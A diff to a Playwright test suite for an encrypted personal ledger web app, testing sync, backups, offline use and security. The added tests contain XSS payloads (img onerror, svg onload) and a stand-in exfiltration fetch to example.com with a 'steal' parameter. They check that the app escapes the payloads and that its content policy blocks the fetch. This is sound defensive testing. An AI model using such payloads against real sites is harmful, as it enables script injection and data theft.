@@ -1,6 +1,6 @@
 import test, { after } from 'node:test'; import assert from 'node:assert/strict';
 import http from 'node:http'; import { readFile } from 'node:fs/promises'; import path from 'node:path';
-import { createRequire } from 'node:module';
+import { createRequire } from 'node:module'; import { fakeBackup } from './fake.mjs';
 const { chromium } = createRequire(process.env.TOOLS + '/x.js')('playwright-core');
 const ROOT = path.resolve(import.meta.dirname, '..'), PORT = 5173, URL_ = `http://localhost:${PORT}/ledger/`, OWNER = 'owner@example.com', PASS = 'copper lantern winter chess';
 const TYPES = { '.html': 'text/html', '.js': 'text/javascript', '.css': 'text/css', '.woff2': 'font/woff2', '.png': 'image/png', '.webmanifest': 'application/manifest+json' };
@@ -29,7 +29,8 @@ async function device(email = OWNER, opts = {}) {
   return { ctx, page, log, signIn: () => page.click('text=Sign in with Google') };
 }
 const status = (p, s) => p.waitForSelector(`#status[data-state=${s}]`, { timeout: 15000 });
-let pc, code;
+let pc, phone, code;
+const say = async (p, t) => { await p.fill('#q', t); await p.keyboard.press('Enter'); };
 test('first set-up: weak passphrase refused, code must be confirmed, entry syncs', async () => {
   pc = await device(); const p = pc.page; await pc.signIn();
   await p.fill('#p1', 'aaaaaaaaaaaaaaaaaa'); await p.fill('#p2', 'aaaaaaaaaaaaaaaaaa'); await p.click('text=Continue'); await p.waitForSelector('text=Too easy to guess');
@@ -41,7 +42,7 @@ test('first set-up: weak passphrase refused, code must be confirmed, entry syncs
 });
 test('the database holds nothing readable', async () => {
   const r = await fetch('http://127.0.0.1:8080/v1/projects/demo-ledger/databases/(default)/documents:runQuery', { method: 'POST', headers: { authorization: 'Bearer owner' }, body: JSON.stringify({ structuredQuery: { from: [{ collectionId: 'e', allDescendants: true }] } }) });
-  const t = await r.text(); assert.match(t, /"c"/); assert.doesNotMatch(t, /pineapple/);
+  const t = await r.text(); assert.match(t, /"e"/); assert.doesNotMatch(t, /pineapple|habits|Exercise|settings/);
 });
 test('nor does the copy on the device', async () => {
   const dump = await pc.page.evaluate(async () => { let out = ''; for (const { name, version } of await indexedDB.databases()) { const db = await new Promise(o => { const r = indexedDB.open(name, version); r.onsuccess = () => o(r.result); });
@@ -52,9 +53,9 @@ test('phone: wrong passphrase refused, right one shows the entry, changes arrive
   const ph = await device(OWNER, { viewport: { width: 390, height: 844 }, hasTouch: true, isMobile: true }), p = ph.page; await ph.signIn();
   await p.fill('#p', 'not the right words'); await p.click('button.go'); await p.waitForSelector('text=That is not right');
   await p.fill('#p', PASS); await p.click('button.go'); await p.waitForSelector('.it >> text=pineapple secret');
-  await p.fill('#q', 'from phone'); await p.click('.add button'); await pc.page.waitForSelector('.it >> text=from phone', { timeout: 15000 });
+  await p.fill('#q', 'from phone'); await p.click('#form .pri'); await pc.page.waitForSelector('.it >> text=from phone', { timeout: 15000 });
   assert.equal(await p.evaluate(() => document.documentElement.scrollWidth), 390);
-  if (process.env.SHOT) await p.screenshot({ path: process.env.SHOT }); await ph.ctx.close();
+  phone = ph;
 });
 test('offline: app opens, entry is kept, then syncs', async () => {
   const p = pc.page; await p.evaluate(() => navigator.serviceWorker.ready.then(() => 1)); for (let i = 0; i < 50 && !await p.evaluate(() => !!navigator.serviceWorker.controller); i++) await p.waitForTimeout(100); await pc.ctx.setOffline(true);
@@ -63,10 +64,58 @@ test('offline: app opens, entry is kept, then syncs', async () => {
   await p.reload(); await p.waitForSelector('.it >> text=typed offline', { timeout: 20000 });
   await pc.ctx.setOffline(false); await status(p, 'synced');
 });
+test('both offline: money typed on each side is all kept', async () => {
+  const a = pc.page, b = phone.page; await status(a, 'synced'); await status(b, 'synced');
+  await pc.ctx.setOffline(true); await phone.ctx.setOffline(true);
+  await say(a, '45 food pcone'); await say(a, '12 transport pctwo'); await say(b, '30 fun phoneone'); await say(b, '+5000 salary');
+  await a.click('#wPlus'); await a.click('#wPlus'); await a.click('#wPlus'); await a.click('#chips button >> nth=0'); await b.click('#chips button >> nth=1');
+  await status(a, 'waiting'); await status(b, 'waiting');
+  await pc.ctx.setOffline(false); await phone.ctx.setOffline(false); await status(a, 'synced'); await status(b, 'synced');
+  for (const p of [a, b]) {
+    for (let i = 0; i < 100 && (await p.locator('#ents .ent').count() < 4 || await p.locator('#chips [aria-pressed=true]').count() < 2 || !(await p.textContent('#wCount')).startsWith('3 ')); i++) await p.waitForTimeout(100);
+    assert.equal(await p.locator('#ents .ent').count(), 4); assert.equal(await p.textContent('#sOut'), '87'); assert.equal(await p.textContent('#sIn'), '5,000');
+    assert.equal(await p.locator('#chips [aria-pressed=true]').count(), 2); assert.match(await p.textContent('#wCount'), /^3 /);
+  }
+});
+test('a quick burst of edits loses nothing', async () => {
+  const p = pc.page; await p.evaluate(() => { for (let i = 0; i < 12; i++) document.getElementById('wPlus').click(); });
+  await status(p, 'synced'); assert.match(await p.textContent('#wCount'), /^15 /);
+  for (let i = 0; i < 100 && !(await phone.page.textContent('#wCount')).startsWith('15 '); i++) await p.waitForTimeout(100); assert.match(await phone.page.textContent('#wCount'), /^15 /);
+});
+test('a backup comes in whole, on both devices, and copies back out the same', async () => {
+  const p = pc.page, b = fakeBackup(); await pc.ctx.grantPermissions(['clipboard-read', 'clipboard-write']);
+  await p.click('#gear'); await p.click('text=Bring in a backup'); await p.fill('#restoreText', '{"nope":1}'); await p.click('#restore'); await p.waitForSelector('text=not a full Ledger backup');
+  await p.fill('#restoreText', JSON.stringify(b)); await p.click('#restore'); await p.waitForSelector('text=This backup holds'); await p.click('#restore'); await p.waitForSelector('text=match the backup');
+  await status(p, 'synced');
+  const out = async q => { await q.evaluate(() => { document.getElementById('backup').textContent = ''; navigator.clipboard.writeText = async t => { window.copied = t; }; document.getElementById('backup').click(); }); return JSON.parse(await q.evaluate(() => window.copied)); };
+  const clean = x => { const { exported, ...r } = x; for (const l of Object.values(r.habitLog)) for (const d of Object.keys(l)) if (!l[d].length) delete l[d]; return r; };
+  assert.deepEqual(clean(await out(p)), clean(b));
+  for (let i = 0; i < 100 && await phone.page.locator('text=Water the plastic plant').count() === 0; i++) await p.waitForTimeout(100);
+  await status(phone.page, 'synced'); assert.deepEqual(clean(await out(phone.page)), clean(b));
+  await p.reload(); await status(p, 'synced'); assert.deepEqual(clean(await out(p)), clean(b)); assert.equal(await p.locator('text=pineapple secret').count(), 0);
+});
+test('text that looks like code is only ever shown as text', async () => {
+  const p = pc.page, evil = '<img src=x onerror=window.hacked=1><svg onload=window.hacked=1>', b = fakeBackup(), m = Object.keys(b.money).sort().at(-1);
+  b.money[m].push({ id: 'zz1', cat: evil, amt: 900, inc: false, note: evil, day: 1 }, { id: 'zz2', cat: '<img/src=x/onerror=window.hacked=1>', amt: 5, inc: true, note: '', day: 1 });
+  for (const v of Object.values(b.items)) for (const k of ['name', 'title', 'who', 'what', 'next', 'note']) if (typeof v[k] === 'string') v[k] = evil + v[k];
+  b.config.habits[0].name = evil; b.config.skills[0].name = evil; b.settings.lang = evil; b.settings.theme = evil;
+  await p.click('#gear'); await p.click('text=Bring in a backup'); await p.fill('#restoreText', JSON.stringify(b)); await p.click('#restore'); await p.click('#restore'); await p.waitForSelector('text=match the backup');
+  for (const t of ['home', 'money', 'work', 'learn', 'review']) { await p.click(`nav [data-t=${t}]`); await p.waitForTimeout(60); }
+  await say(p, '+7 <img/src=x/onerror=window.hacked=1>'); await status(p, 'synced');
+  assert.equal(await p.evaluate(() => window.hacked), undefined); assert.equal(await p.locator('img, svg[onload]').count(), 0);
+  await p.click('#gear'); await p.fill('#restoreText', JSON.stringify(fakeBackup())); await p.click('#restore'); await p.click('#restore'); await p.waitForSelector('text=match the backup'); await status(p, 'synced'); await p.reload(); await status(p, 'synced');
+});
+test('the page refuses scripts, styles and connections from anywhere else', async () => {
+  const p = pc.page, r = await p.evaluate(async () => {
+    const x = document.createElement('script'); x.textContent = 'window.hacked=2'; document.head.append(x);
+    const y = await new Promise(o => { const s = document.createElement('script'); s.src = 'https://example.com/x.js'; s.onerror = () => o('blocked'); s.onload = () => o('ran'); document.head.append(s); });
+    const z = await fetch('https://example.com/?steal=1').then(() => 'sent', () => 'blocked'); return [window.hacked, y, z]; });
+  assert.deepEqual(r, [undefined, 'blocked', 'blocked']); pc.log.length = 0;
+});
 test('lock, then unlock with the recovery code and a new passphrase', async () => {
-  const p = pc.page; await p.click('text=Lock this device'); await p.waitForSelector('text=Unlock this device'); assert.equal(await p.locator('.it').count(), 0);
+  const p = pc.page; await p.click('#gear'); await p.click('#lockDevice'); await p.waitForSelector('text=Unlock this device'); assert.equal(await p.locator('.it').count(), 0); assert.doesNotMatch(await p.content(), /plastic plant/);
   await p.click('text=I forgot it'); await p.fill('#rc', code); await p.fill('#n1', 'new words for my ledger'); await p.fill('#n2', 'new words for my ledger'); await p.click('text=Save and unlock');
-  await p.waitForSelector('.it >> text=typed offline');
+  await p.waitForSelector('.it >> text=Water the plastic plant');
   // the Firebase code pings a google.com image when offline; the page rules block it on purpose
   assert.deepEqual(pc.log.filter(x => !/cleardot.gif|ERR_INTERNET_DISCONNECTED|Failed to load resource|Could not reach Cloud Firestore/i.test(x)), []);
 });
